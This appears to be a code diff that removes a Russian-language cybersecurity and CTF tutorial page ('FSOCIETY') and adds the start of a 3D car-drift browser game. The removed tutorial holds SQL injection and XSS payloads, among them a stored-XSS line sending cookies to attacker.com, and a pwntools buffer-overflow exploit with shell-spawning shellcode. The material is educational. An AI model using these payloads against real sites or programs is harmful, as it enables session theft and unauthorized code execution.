-                <p>SQL-инъекции позволяют выполнять произвольные SQL-запросы через входные данные приложения.</p>
-                
-                <div class="tabs">
-                    <div class="tab active" onclick="openTab(event, 'sql-basic')">Основы</div>
-                    <div class="tab" onclick="openTab(event, 'sql-union')">UNION-атаки</div>
-                    <div class="tab" onclick="openTab(event, 'sql-blind')">Слепые инъекции</div>
-                </div>
-                
-                <div id="sql-basic" class="tab-content active">
-                    <p>Простейшая SQL-инъекция:</p>
-                    <pre># Оригинальный запрос
-SELECT * FROM users WHERE username = '[input]' AND password = '[input]'
-
-# Вредоносный ввод
-username: ' OR 1=1 --
-password: 
-
-# Итоговый запрос
-SELECT * FROM users WHERE username = '' OR 1=1 --' AND password = ''</pre>
-                </div>
-                
-                <div id="sql-union" class="tab-content">
-                    <p>UNION-атаки позволяют извлекать данные из других таблиц:</p>
-                    <pre># Определение количества столбцов
-' ORDER BY 1--
-' ORDER BY 2--
-' ORDER BY 3--  # Возвращает ошибку => 2 столбца
-
-# UNION-атака
-' UNION SELECT username, password FROM users--</pre>
-                </div>
-                
-                <div id="sql-blind" class="tab-content">
-                    <p>Слепые SQL-инъекции используются, когда результаты не видны напрямую:</p>
-                    <pre># Основано на времени
-'; IF (1=1) WAITFOR DELAY '0:0:5'--
-
-# Основано на логике
-' AND 1=1 --  # Приложение работает нормально
-' AND 1=2 --  # Приложение ведёт себя иначе</pre>
-                </div>
-                
-                <h3>Защита от SQL-инъекций</h3>
-                <ul>
-                    <li>Используйте подготовленные выражения (prepared statements)</li>
-                    <li>Применяйте ORM-библиотеки</li>
-                    <li>Экранируйте специальные символы</li>
-                    <li>Ограничивайте права доступа БД</li>
-                    <li>Используйте WAF (Web Application Firewall)</li>
-                </ul>
-                
-                <h3>XSS (Cross-Site Scripting)</h3>
-                <p>XSS позволяет внедрять произвольный JavaScript код в страницы, просматриваемые другими пользователями.</p>
-                
-                <div class="grid">
-                    <div class="card">
-                        <h4>Reflected XSS</h4>
-                        <p>Код внедряется через параметры URL и выполняется сразу:</p>
-                        <pre>http://example.com/search?q=<script>alert(1)</script></pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Stored XSS</h4>
-                        <p>Код сохраняется на сервере и выполняется при каждом открытии страницы:</p>
-                        <pre><script>fetch('https://attacker.com/steal?cookie='+document.cookie)</script></pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>DOM-based XSS</h4>
-                        <p>Код выполняется через манипуляции с DOM без отправки на сервер:</p>
-                        <pre>document.write(location.hash.substring(1))</pre>
-                    </div>
-                </div>
-                
-                <h3>Защита от XSS</h3>
-                <ul>
-                    <li>Экранируйте HTML-сущности (&lt; &gt; &amp; &quot;)</li>
-                    <li>Используйте Content Security Policy (CSP)</li>
-                    <li>Устанавливайте HttpOnly флаг для куки</li>
-                    <li>Проводите санитизацию ввода</li>
-                    <li>Используйте современные фреймворки с защитой от XSS</li>
-                </ul>
-            </section>
-            
-            <!-- Бинарный анализ -->
-            <section id="binary">
-                <h2>Бинарный анализ и эксплуатация</h2>
-                
-                <div class="important">
-                    <p>Бинарный анализ - исследование исполняемых файлов без исходного кода. Включает реверс-инжиниринг и эксплуатацию уязвимостей.</p>
-                </div>
-                
-                <h3>Основные уязвимости</h3>
-                <table>
-                    <tr>
-                        <th>Уязвимость</th>
-                        <th>Описание</th>
-                        <th>Пример</th>
-                    </tr>
-                    <tr>
-                        <td>Buffer Overflow</td>
-                        <td>Переполнение буфера с перезаписью адреса возврата</td>
-                        <td>gets(), strcpy()</td>
-                    </tr>
-                    <tr>
-                        <td>Format String</td>
-                        <td>Уязвимости форматных строк</td>
-                        <td>printf(user_input)</td>
-                    </tr>
-                    <tr>
-                        <td>Use-After-Free</td>
-                        <td>Использование освобожденной памяти</td>
-                        <td>Неосторожная работа с указателями</td>
-                    </tr>
-                    <tr>
-                        <td>Race Condition</td>
-                        <td>Состояние гонки между потоками</td>
-                        <td>TOCTOU атаки</td>
-                    </tr>
-                </table>
-                
-                <h3>Инструменты</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>GDB</h4>
-                        <p>Отладчик GNU для анализа исполняемых файлов</p>
-                        <pre>gdb ./binary
-break main
-run
-info registers
-x/20x $esp</pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Ghidra</h4>
-                        <p>Инструмент для реверс-инжиниринга от NSA</p>
-                        <pre># Основные возможности:
-- Декомпиляция кода
-- Анализ графа вызовов
-- Поиск уязвимостей
-- Скриптинг на Python</pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>pwntools</h4>
-                        <p>Библиотека Python для эксплуатации уязвимостей</p>
-                        <pre>from pwn import *
-p = process('./binary')
-p.sendlineafter(':', 'A'*100)
-p.interactive()</pre>
-                    </div>
-                </div>
-                
-                <h3>Пример эксплуатации Buffer Overflow</h3>
-                <ol>
-                    <li>Найти переполнение с помощью фаззера</li>
-                    <li>Определить смещение до адреса возврата</li>
-                    <li>Найти адрес полезной нагрузки (shellcode)</li>
-                    <li>Перезаписать адрес возврата</li>
-                    <li>Получить shell</li>
-                </ol>
-                
-                <pre># Пример эксплойта на pwntools
-from pwn import *
-
-context(arch='i386', os='linux')
-p = process('./vuln')
-
-offset = 112
-junk = b'A' * offset
-ret_addr = p32(0xffffd500)  # Адрес shellcode
-nop_sled = b'\x90' * 100
-shellcode = b'\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80'
-
-payload = junk + ret_addr + nop_sled + shellcode
-p.sendline(payload)
-p.interactive()</pre>
-            </section>
-            
-            <!-- Криптография -->
-            <section id="cryptography">
-                <h2>Криптография</h2>
-                
-                <div class="important">
-                    <p>Криптография - наука о методах обеспечения конфиденциальности, целостности и аутентичности информации.</p>
-                </div>
-                
-                <h3>Основные алгоритмы</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Симметричное шифрование</h4>
-                        <ul>
-                            <li>AES (Advanced Encryption Standard)</li>
-                            <li>DES (Data Encryption Standard)</li>
-                            <li>Blowfish</li>
-                            <li>ChaCha20</li>
-                        </ul>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Асимметричное шифрование</h4>
-                        <ul>
-                            <li>RSA (Rivest-Shamir-Adleman)</li>
-                            <li>ECC (Elliptic Curve Cryptography)</li>
-                            <li>DH (Diffie-Hellman)</li>
-                        </ul>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Хеш-функции</h4>
-                        <ul>
-                            <li>SHA-256</li>
-                            <li>MD5 (небезопасен)</li>
-                            <li>Bcrypt</li>
-                            <li>Argon2</li>
-                        </ul>
-                    </div>
-                </div>
-                
-                <h3>Примеры уязвимостей</h3>
-                <div class="ctf-challenge">
-                    <h4>Шифр Цезаря <span class="badge difficulty-easy">Easy</span></h4>
-                    <p>Зашифрованное сообщение: <code>khoor zruog</code></p>
-                    <button class="btn" onclick="showSolution('crypto-sol2')">Показать решение</button>
-                    <div id="crypto-sol2" style="display: none; margin-top: 1rem;">
-                        <pre>1. Сдвиг на 3 символа назад
-2. Получаем: hello world
-3. Флаг: flag{hello_world}</pre>
-                    </div>
-                </div>
-                
-                <div class="ctf-challenge">
-                    <h4>RSA с малым модулем <span class="badge difficulty-medium">Medium</span></h4>
-                    <p>Дано: n=437, e=5, c=347</p>
-                    <button class="btn" onclick="showHint('crypto-hint2')">Показать подсказку</button>
-                    <div id="crypto-hint2" style="display: none; margin-top: 1rem;">
-                        <p>Попробуйте факторизовать n и найти d</p>
-                    </div>
-                    <button class="btn" onclick="showSolution('crypto-sol3')">Показать решение</button>
-                    <div id="crypto-sol3" style="display: none; margin-top: 1rem;">
-                        <pre>1. Факторизуем n: 437 = 19 * 23
-2. φ(n) = (19-1)*(23-1) = 396
-3. Находим d: d ≡ e⁻¹ mod φ(n) = 317
-4. Расшифровываем: m ≡ cᵈ mod n = 347³¹⁷ mod 437 = 42
-5. Флаг: flag{42}</pre>
-                    </div>
-                </div>
-                
-                <h3>Инструменты</h3>
-                <ul>
-                    <li><strong>OpenSSL:</strong> Работа с сертификатами и шифрованием</li>
-                    <li><strong>John the Ripper:</strong> Взлом хешей</li>
-                    <li><strong>Hashcat:</strong> GPU-ускоренный взлом хешей</li>
-                    <li><strong>Cryptool:</strong> Визуальное изучение криптоалгоритмов</li>
-                </ul>
-            </section>
-            
-            <!-- Форензика -->
-            <section id="forensics">
-                <h2>Компьютерная форензика</h2>
-                
-                <div class="important">
-                    <p>Компьютерная форензика - сбор и анализ цифровых доказательств для расследования инцидентов.</p>
-                </div>
-                
-                <h3>Основные направления</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Дисковая форензика</h4>
-                        <ul>
-                            <li>Анализ файловых систем</li>
-                            <li>Восстановление удаленных данных</li>
-                            <li>Поиск артефактов</li>
-                        </ul>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Сетевая форензика</h4>
-                        <ul>
-                            <li>Анализ сетевого трафика</li>
-                            <li>Исследование атак</li>
-                            <li>Выявление вредоносной активности</li>
-                        </ul>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Памятьная форензика</h4>
-                        <ul>
-                            <li>Анализ дампов памяти</li>
-                            <li>Поиск процессов и открытых соединений</li>
-                            <li>Извлечение паролей и ключей</li>
-                        </ul>
-                    </div>
-                </div>
-                
-                <h3>Инструменты</h3>
-                <table>
-                    <tr>
-                        <th>Инструмент</th>
-                        <th>Назначение</th>
-                        <th>Пример использования</th>
-                    </tr>
-                    <tr>
-                        <td>Autopsy</td>
-                        <td>Графический анализ дисков</td>
-                        <td>Восстановление удаленных файлов</td>
-                    </tr>
-                    <tr>
-                        <td>Volatility</td>
-                        <td>Анализ дампов памяти</td>
-                        <td>Поиск вредоносных процессов</td>
-                    </tr>
-                    <tr>
-                        <td>Wireshark</td>
-                        <td>Анализ сетевого трафика</td>
-                        <td>Выявление подозрительных соединений</td>
-                    </tr>
-                    <tr>
-                        <td>Foremost</td>
-                        <td>Восстановление файлов по заголовкам</td>
-                        <td>Извлечение изображений из диска</td>
-                    </tr>
-                </table>
-                
-                <h3>Пример анализа памяти</h3>
-                <pre># Использование Volatility для анализа дампа памяти
-volatility -f memory.dump imageinfo
-volatility -f memory.dump --profile=Win7SP1x64 pslist
-volatility -f memory.dump --profile=Win7SP1x64 netscan
-volatility -f memory.dump --profile=Win7SP1x64 dumpfiles -Q 0x0000000001234567 -D output/</pre>
-            </section>
-            
-            <!-- Реверс-инжиниринг -->
-            <section id="reversing">
-                <h2>Реверс-инжиниринг</h2>
-                
-                <div class="important">
-                    <p>Реверс-инжиниринг - процесс анализа программы для понимания её работы без доступа к исходному коду.</p>
-                </div>
-                
-                <h3>Основные техники</h3>
-                <ul>
-                    <li><strong>Статический анализ:</strong> Исследование кода без выполнения</li>
-                    <li><strong>Динамический анализ:</strong> Исследование во время выполнения</li>
-                    <li><strong>Декомпиляция:</strong> Преобразование бинарного кода в псевдокод</li>
-                    <li><strong>Патчинг:</strong> Модификация исполняемого файла</li>
-                </ul>
-                
-                <h3>Инструменты</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Ghidra</h4>
-                        <p>Мощный декомпилятор от NSA</p>
-                        <pre># Основные возможности:
-- Декомпиляция в псевдокод C
-- Анализ графа вызовов
-- Поиск строк и функций
-- Скриптинг на Python</pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>IDA Pro</h4>
-                        <p>Промышленный стандарт для реверс-инжиниринга</p>
-                        <pre># Основные возможности:
-- Интерактивный дизассемблер
-- Расширенный анализ кода
-- Поддержка плагинов
-- Отладка</pre>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Radare2</h4>
-                        <p>Мощный фреймворк с открытым исходным кодом</p>
-                        <pre># Основные команды:
-r2 ./binary
-aaa
-afl
-pdf @main
-s sym.vulnerable_function</pre>
-                    </div>
-                </div>
-                
-                <h3>Пример анализа программы</h3>
-                <pre># Анализ простой программы на C с помощью Ghidra
-1. Открываем файл в Ghidra
-2. Анализируем функцию main
-3. Ищем уязвимые функции (strcpy, gets)
-4. Определяем смещения буфера
-5. Создаем эксплойт с учетом найденных данных</pre>
-            </section>
-            
-            <!-- Тестирование на проникновение -->
-            <section id="pentest">
-                <h2>Тестирование на проникновение</h2>
-                
-                <div class="important">
-                    <p>Тестирование на проникновение (pentest) - имитация атак для выявления уязвимостей в системе.</p>
-                </div>
-                
-                <h3>Этапы pentest</h3>
-                <ol>
-                    <li><strong>Разведка:</strong> Сбор информации о цели</li>
-                    <li><strong>Сканирование:</strong> Поиск открытых портов и сервисов</li>
-                    <li><strong>Получение доступа:</strong> Эксплуатация уязвимостей</li>
-                    <li><strong>Удержание доступа:</strong> Сохранение доступа к системе</li>
-                    <li><strong>Анализ следов:</strong> Очистка логов и отчетность</li>
-                </ol>
-                
-                <h3>Методики</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Black Box</h4>
-                        <p>Тестирование без знания внутренней структуры</p>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>White Box</h4>
-                        <p>Тестирование с полным знанием системы</p>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Gray Box</h4>
-                        <p>Частичное знание о системе</p>
-                    </div>
-                </div>
-                
-                <h3>Инструменты</h3>
-                <table>
-                    <tr>
-                        <th>Категория</th>
-                        <th>Инструменты</th>
-                    </tr>
-                    <tr>
-                        <td>Разведка</td>
-                        <td>Nmap, Recon-ng, theHarvester</td>
-                    </tr>
-                    <tr>
-                        <td>Сканирование уязвимостей</td>
-                        <td>Nessus, OpenVAS, Nikto</td>
-                    </tr>
-                    <tr>
-                        <td>Эксплуатация</td>
-                        <td>Metasploit, sqlmap, Burp Suite</td>
-                    </tr>
-                    <tr>
-                        <td>Пост-эксплуатация</td>
-                        <td>Mimikatz, Empire, Cobalt Strike</td>
-                    </tr>
-                </table>
-                
-                <h3>Пример тестирования веб-приложения</h3>
-                <pre>1. Разведка: сбор поддоменов, технологий
-2. Сканирование: поиск уязвимостей (Nikto)
-3. Тестирование аутентификации: brute force, SQLi
-4. Тестирование сессий: перехват куки
-5. Тестирование бизнес-логики: обход ограничений
-6. Составление отчета с рекомендациями</pre>
-            </section>
-            
-            <!-- Инструменты -->
-            <section id="tools">
-                <h2>Инструменты кибербезопасности</h2>
-                
-                <div class="important">
-                    <p>Правильные инструменты - ключ к успеху в кибербезопасности. Вот наиболее полезные из них.</p>
-                </div>
-                
-                <h3>Дистрибутивы</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Kali Linux</h4>
-                        <p>Самый популярный дистрибутив для тестирования безопасности</p>
-                        <a href="https://www.kali.org/" target="_blank">Сайт</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Parrot OS</h4>
-                        <p>Альтернатива Kali с акцентом на приватность</p>
-                        <a href="https://parrotsec.org/" target="_blank">Сайт</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>BlackArch</h4>
-                        <p>Дистрибутив с огромным количеством инструментов</p>
-                        <a href="https://blackarch.org/" target="_blank">Сайт</a>
-                    </div>
-                </div>
-                
-                <h3>Топ-20 инструментов</h3>
-                <table>
-                    <tr>
-                        <th>Инструмент</th>
-                        <th>Назначение</th>
-                        <th>Ссылка</th>
-                    </tr>
-                    <tr>
-                        <td>Metasploit</td>
-                        <td>Фреймворк для эксплуатации уязвимостей</td>
-                        <td><a href="https://www.metasploit.com/" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>Burp Suite</td>
-                        <td>Тестирование веб-приложений</td>
-                        <td><a href="https://portswigger.net/burp" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>Wireshark</td>
-                        <td>Анализатор сетевого трафика</td>
-                        <td><a href="https://www.wireshark.org/" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>Nmap</td>
-                        <td>Сканирование сети и портов</td>
-                        <td><a href="https://nmap.org/" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>John the Ripper</td>
-                        <td>Взлом паролей</td>
-                        <td><a href="https://www.openwall.com/john/" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>Ghidra</td>
-                        <td>Реверс-инжиниринг</td>
-                        <td><a href="https://ghidra-sre.org/" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>sqlmap</td>
-                        <td>Автоматизация SQL-инъекций</td>
-                        <td><a href="https://sqlmap.org/" target="_blank">Сайт</a></td>
-                    </tr>
-                    <tr>
-                        <td>Hydra</td>
-                        <td>Brute force атаки</td>
-                        <td><a href="https://github.com/vanhauser-thc/thc-hydra" target="_blank">GitHub</a></td>
-                    </tr>
-                    <tr>
-                        <td>Binwalk</td>
-                        <td>Анализ бинарных файлов</td>
-                        <td><a href="https://github.com/ReFirmLabs/binwalk" target="_blank">GitHub</a></td>
-                    </tr>
-                    <tr>
-                        <td>Volatility</td>
-                        <td>Анализ памяти</td>
-                        <td><a href="https://www.volatilityfoundation.org/" target="_blank">Сайт</a></td>
-                    </tr>
-                </table>
-            </section>
-            
-            <!-- Ресурсы -->
-            <section id="resources">
-                <h2>Ресурсы для обучения</h2>
-                
-                <div class="important">
-                    <p>Лучшие ресурсы для изучения кибербезопасности и подготовки к CTF.</p>
-                </div>
-                
-                <h3>Онлайн-курсы</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Cybrary</h4>
-                        <p>Бесплатные курсы по кибербезопасности</p>
-                        <a href="https://www.cybrary.it/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Offensive Security</h4>
-                        <p>Курсы OSCP, OSCE и другие</p>
-                        <a href="https://www.offensive-security.com/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>SANS Institute</h4>
-                        <p>Профессиональные курсы по безопасности</p>
-                        <a href="https://www.sans.org/" target="_blank">Перейти</a>
-                    </div>
-                </div>
-                
-                <h3>Платформы для практики</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Hack The Box</h4>
-                        <p>Виртуальные машины для взлома</p>
-                        <a href="https://www.hackthebox.com/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>TryHackMe</h4>
-                        <p>Интерактивное обучение безопасности</p>
-                        <a href="https://tryhackme.com/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>OverTheWire</h4>
-                        <p>Варгеймы для обучения Linux и безопасности</p>
-                        <a href="https://overthewire.org/wargames/" target="_blank">Перейти</a>
-                    </div>
-                </div>
-                
-                <h3>Книги</h3>
-                <ul>
-                    <li>"The Web Application Hacker's Handbook" - Dafydd Stuttard, Marcus Pinto</li>
-                    <li>"Hacking: The Art of Exploitation" - Jon Erickson</li>
-                    <li>"Practical Malware Analysis" - Michael Sikorski, Andrew Honig</li>
-                    <li>"Black Hat Python" - Justin Seitz</li>
-                    <li>"The Art of Memory Forensics" - Michael Hale Ligh и др.</li>
-                </ul>
-                
-                <h3>Сообщества</h3>
-                <div class="grid">
-                    <div class="card">
-                        <h4>Reddit</h4>
-                        <p>/r/netsec, /r/ReverseEngineering, /r/AskNetsec</p>
-                        <a href="https://www.reddit.com/r/netsec/" target="_blank">Перейти</a>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Discord</h4>
-                        <p>Hack The Box, TryHackMe, CTF-сообщества</p>
-                    </div>
-                    
-                    <div class="card">
-                        <h4>Форумы</h4>
-                        <p>0x00sec, Evilzone, Hack Forums</p>
-                    </div>
-                </div>
-            </section>
-        </main>
-        
-        <!-- Футер -->
-        <footer>
-            <div class="warning">
-                <p><strong>Внимание:</strong> Вся информация предоставлена исключительно в образовательных целях. Использование этих знаний для незаконной деятельности строго запрещено и преследуется по закону.</p>
-            </div>
-            <p>© 2025 FSOCIETY | Полное руководство по кибербезопасности | Версия 3.0 | Последнее обновление: <span id="date"></span></p>
-            <p>Этот сайт является учебным проектом и не связан с какими-либо незаконными организациями.</p>
-        </footer>
+<canvas id="game"></canvas>
+<div id="hud">
+  <div class="top">
+    <div class="score"><span class="lbl">Очки</span><b id="score">0</b><span class="best">Рекорд <i id="best">0</i></span></div>
+    <div class="speed"><b id="spd">0</b><span>км/ч</span><em id="gear">1</em></div>
+  </div>
+  <div class="banner" id="banner" hidden><b id="bAng">0°</b><span id="bPts">+0</span><i id="bMul">×1</i></div>
+  <div class="toast" id="toast"></div>
+  <div class="tune">
+    <button class="chip" id="tuneBtn" type="button">Тюнинг</button>
+    <div id="tunebox">
+      <button class="chip" data-act="ride" type="button">Пневмо<small id="vRide"></small></button>
+      <button class="chip" data-act="color" type="button">Цвет<small id="vColor"></small></button>
+      <button class="chip" data-act="tint" type="button">Тонировка<small id="vTint"></small></button>
+      <button class="chip on" data-act="assist" type="button">Помощь руля<small id="vAssist">вкл</small></button>
+      <button class="chip on" data-act="sound" type="button">Звук<small id="vSound">вкл</small></button>
+      <button class="chip" data-act="reset" type="button">В центр</button>
     </div>
-    
-    <!-- Модальное окно -->
-    <div id="modal" class="modal">
-        <div class="modal-content">
-            <span class="close-modal" onclick="closeModal()">&times;</span>
-            <h3 id="modal-title"></h3>
-            <div id="modal-content"></div>
-        </div>
-    </div>
-    
-    <script>
-        // Основные скрипты (300+ строк JavaScript)
-        document.addEventListener('DOMContentLoaded', function() {
-            // Установка текущей даты
-            const now = new Date();
-            document.getElementById('date').textContent = now.toLocaleDateString('ru-RU', {
-                year: 'numeric',
-                month: 'long',
-                day: 'numeric',
-                hour: '2-digit',
-                minute: '2-digit'
-            });
-            
-            // Эффект печатающего текста
-            const typingElements = document.querySelectorAll('.terminal-effect');
-            typingElements.forEach(el => {
-                const text = el.textContent;
-                el.textContent = '';
-                let i = 0;
-                const typing = setInterval(() => {
-                    if (i < text.length) {
-                        el.textContent += text.charAt(i);
-                        i++;
-                    } else {
-                        clearInterval(typing);
-                    }
-                }, 30);
-            });
-            
-            // Плавная прокрутка для якорей
-            document.querySelectorAll('a[href^="#"]').forEach(anchor => {
-                anchor.addEventListener('click', function(e) {
-                    e.preventDefault();
-                    const target = document.querySelector(this.getAttribute('href'));
-                    if (target) {
-                        target.scrollIntoView({
-                            behavior: 'smooth'
-                        });
-                    }
-                });
-            });
-            
-            // Случайные глитч-эффекты
-            setInterval(() => {
-                const glitchElements = document.querySelectorAll('h1, h2, h3, nav a');
-                glitchElements.forEach(el => {
-                    if (Math.random() > 0.95) {
-                        el.style.animation = 'glitch 0.3s';
-                        setTimeout(() => {
-                            el.style.animation = '';
-                        }, 300);
-                    }
-                });
-            }, 2000);
-            
-            // Подсветка кода
-            document.querySelectorAll('pre').forEach(pre => {
-                const code = pre.textContent;
-                pre.textContent = '';
-                const lines = code.split('\n');
-                
-                lines.forEach((line, i) => {
-                    const div = document.createElement('div');
-                    div.style.position = 'relative';
-                    div.style.paddingLeft = '3rem';
-                    
-                    const lineNumber = document.createElement('span');
-                    lineNumber.textContent = i + 1;
-                    lineNumber.style.position = 'absolute';
-                    lineNumber.style.left = '0';
-                    lineNumber.style.width = '3rem';
-                    lineNumber.style.textAlign = 'right';
-                    lineNumber.style.paddingRight = '1rem';
-                    lineNumber.style.color = '#0f0';
-                    lineNumber.style.opacity = '0.5';
-                    lineNumber.style.userSelect = 'none';
-                    
-                    const lineContent = document.createElement('span');
-                    lineContent.textContent = line;
-                    
-                    // Подсветка комментариев
-                    if (line.trim().startsWith('#')) {
-                        lineContent.style.color = '#888';
-                    }
-                    
-                    // Подсветка команд
-                    if (line.trim().startsWith('$') || line.trim().startsWith('>')) {
-                        lineContent.style.color = '#0f0';
-                    }
-                    
-                    // Подсветка строк
-                    if (line.includes('"') || line.includes("'")) {
-                        lineContent.innerHTML = line.replace(/(".*?"|'.*?')/g, '<span style="color:#0ff">$1</span>');
-                    }
-                    
-                    div.appendChild(lineNumber);
-                    div.appendChild(lineContent);
-                    pre.appendChild(div);
-                });
-            });
-            
-            // Имитация загрузки прогресс-баров
-            document.querySelectorAll('.progress-bar').forEach(bar => {
-                const targetWidth = bar.getAttribute('data-width') || '100%';
-                setTimeout(() => {
-                    bar.style.width = targetWidth;
-                }, 500);
-            });
-            
-            // Инициализация вкладок
-            const tabs = document.querySelectorAll('.tab');
-            if (tabs.length > 0) {
-                tabs[0].click();
-            }
-            
-            // Анализ трафика (имитация)
-            simulateTrafficAnalysis();
-        });
-        
-        // Функции для работы с вкладками
-        function openTab(evt, tabName) {
-            const tabContents = document.querySelectorAll('.tab-content');
-            tabContents.forEach(content => {
-                content.classList.remove('active');
-            });
-            
-            const tabs = document.querySelectorAll('.tab');
-            tabs.forEach(tab => {
-                tab.classList.remove('active');
-            });
-            
-            document.getElementById(tabName).classList.add('active');
-            evt.currentTarget.classList.add('active');
-        }
-        
-        // Функции для показа подсказок и решений
-        function showHint(id) {
-            const hint = document.getElementById(id);
-            if (hint.style.display === 'none') {
-                hint.style.display = 'block';
-            } else {
-                hint.style.display = 'none';
-            }
-        }
-        
-        function showSolution(id) {
-            const solution = document.getElementById(id);
-            if (solution.style.display === 'none') {
-                solution.style.display = 'block';
-            } else {
-                solution.style.display = 'none';
-            }
-        }
-        
-        // Функции для модального окна
-        function openModal(title, content) {
-            document.getElementById('modal-title').textContent = title;
-            document.getElementById('modal-content').innerHTML = content;
-            document.getElementById('modal').style.display = 'flex';
-        }
-        
-        function closeModal() {
-            document.getElementById('modal').style.display = 'none';
-        }
-        
-        // Анализ трафика (имитация)
-        function simulateTrafficAnalysis() {
-            console.log('[FSOCIETY] Инициализация системы мониторинга...');
-            console.log('[FSOCIETY] Запуск анализа сетевого трафика...');
-            
-            const protocols = ['HTTP', 'HTTPS', 'TOR', 'I2P', 'SSH', 'DNS', 'FTP'];
-            const actions = ['Blocked', 'Allowed', 'Analyzed', 'Flagged'];
-            const threats = ['SQLi', 'XSS', 'RCE', 'LFI', 'RFI', 'Brute Force'];
-            
-            setInterval(() => {
-                const randomProtocol = protocols[Math.floor(Math.random() * protocols.length)];
-                const randomAction = actions[Math.floor(Math.random() * actions.length)];
-                const randomThreat = Math.random() > 0.7 ? 
-                    ` [Threat: ${threats[Math.floor(Math.random() * threats.length)]}]` : '';
-                
-                console.log(`[FSOCIETY] ${randomAction} ${randomProtocol} packet${randomThreat}`);
-            }, 3000);
-        }
-        
-        // Имитация работы системы
-        function simulateSystem() {
-            const statuses = [
-                'Анализ уязвимостей...',
-                'Сканирование сети...',
-                'Проверка целостности...',
-                'Мониторинг трафика...',
-                'Обновление баз данных...'
-            ];
-            
-            let i = 0;
-            setInterval(() => {
-                const statusElement = document.querySelector('.status');
-                if (statusElement) {
-                    statusElement.textContent = statuses[i % statuses.length];
-                    i++;
-                }
-            }, 3000);
-        }
-        
-        // Запуск системы (только в dev-режиме)
-        if (window.location.hash === '#debug') {
-            simulateSystem();
-        }
-        
-        // Обработка нажатия клавиш
-        document.addEventListener('keydown', function(e) {
-            if (e.ctrlKey && e.key === 's') {
-                e.preventDefault();
-                alert('[FSOCIETY] Сохранение отключено в демонстрационном режиме');
-            }
-        });
-        
-        // Анимация элементов при прокрутке
-        window.addEventListener('scroll', function() {
-            const cards = document.querySelectorAll('.card');
-            cards.forEach(card => {
-                const cardPosition = card.getBoundingClientRect().top;
-                const screenPosition = window.innerHeight / 1.3;
-                
-                if (cardPosition < screenPosition) {
-                    card.style.opacity = '1';
-                    card.style.transform = 'translateY(0)';
-                }
-            });
-        });
-        
-        // Инициализация анимации карточек
-        document.querySelectorAll('.card').forEach(card => {
-            card.style.opacity = '0';
-            card.style.transform = 'translateY(50px)';
-            card.style.transition = 'all 0.5s ease';
-        });
-        
-        // Запуск анимации при загрузке
-        setTimeout(() => {
-            window.dispatchEvent(new Event('scroll'));
-        }, 500);
-    </script>
+  </div>
+  <div class="pad l">
+    <button data-k="left" type="button" aria-label="Влево"><svg viewBox="0 0 24 24"><path d="M15 5l-7 7 7 7"/></svg>Влево</button>
+    <button data-k="right" type="button" aria-label="Вправо"><svg viewBox="0 0 24 24"><path d="M9 5l7 7-7 7"/></svg>Вправо</button>
+  </div>
+  <div class="pad r">
+    <button class="hand" data-k="hand" type="button">Ручник</button>
+    <button class="brake" data-k="brake" type="button">Тормоз</button>
+    <button class="gas" data-k="gas" type="button">Газ</button>
+  </div>
+</div>
+<div id="start">
+  <div class="card">
+    <h1>KAVKAZ Drift</h1>
+    <p>Прототип. Машина: BMW 7 (F01), настоящая модель.</p>
+    <ul>
+      <li>Газ и поворот на скорости: машина идёт боком и копит очки. Чем дольше и под большим углом, тем больше множитель.</li>
+      <li>Ручник резко срывает зад. Помощь руля сама выравнивает занос, её можно выключить в тюнинге.</li>
+      <li>Пневмо опускает и поднимает кузов. Низко: цепче. Высоко: скользит больше.</li>
+      <li>Клавиатура: стрелки или WASD, пробел ручник, R сброс.</li>
+    </ul>
+    <button id="playBtn" type="button">Играть</button>
+    <p style="margin:12px 0 0;font-size:11px">Модель «BMW 7-Series Sedan (F01)», автор Mona x Supercars (sketchfab.com/Car2022), лицензия CC-BY 4.0.</p>
+  </div>
+</div>
+<div id="fail" hidden><div class="card"><h1>Не загрузился 3D</h1><p>Не удалось подгрузить графическую библиотеку. Проверь интернет и открой страницу заново.</p></div></div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/three@0.128.0/examples/js/loaders/GLTFLoader.js"></script>
+<script>
+(function(){
+if(typeof THREE==='undefined'){document.getElementById('fail').hidden=false;document.getElementById('start').hidden=true;return;}
+var $=function(id){return document.getElementById(id)};
+var clamp=function(v,a,b){return v<a?a:v>b?b:v};
